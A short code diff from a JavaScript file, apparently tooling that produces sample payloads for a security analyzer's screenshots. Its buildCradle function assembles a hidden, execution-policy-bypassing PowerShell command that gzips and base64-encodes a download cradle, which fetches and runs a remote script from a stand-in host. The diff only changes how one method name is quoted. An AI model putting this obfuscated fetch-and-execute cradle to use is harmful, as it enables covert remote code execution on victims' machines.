@@ -63,9 +63,7 @@ const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 function buildCradle() {
   const stage2 = "IEX (New-Object Net.WebClient).DownloadString('https://update-check.example.net/s2.ps1')";
   const gz = zlib.gzipSync(Buffer.from(stage2, 'utf8')).toString('base64');
-  // Quoted method name: `]::FromBase64String` currently also yields a bogus
-  // "::f" IPv6 indicator in the analyzer, which must not appear in a store shot.
-  const stage1 = `$s=[IO.MemoryStream]::new([Convert]::'FromBase64String'('${gz}'));` +
+  const stage1 = `$s=[IO.MemoryStream]::new([Convert]::FromBase64String('${gz}'));` +
     "IEX ([IO.StreamReader]::new([IO.Compression.GzipStream]::new($s,'Decompress'))).ReadToEnd()";
   return 'powershell.exe -NoP -NonI -W Hidden -Exec Bypass -enc ' + Buffer.from(stage1, 'utf16le').toString('base64');
 }
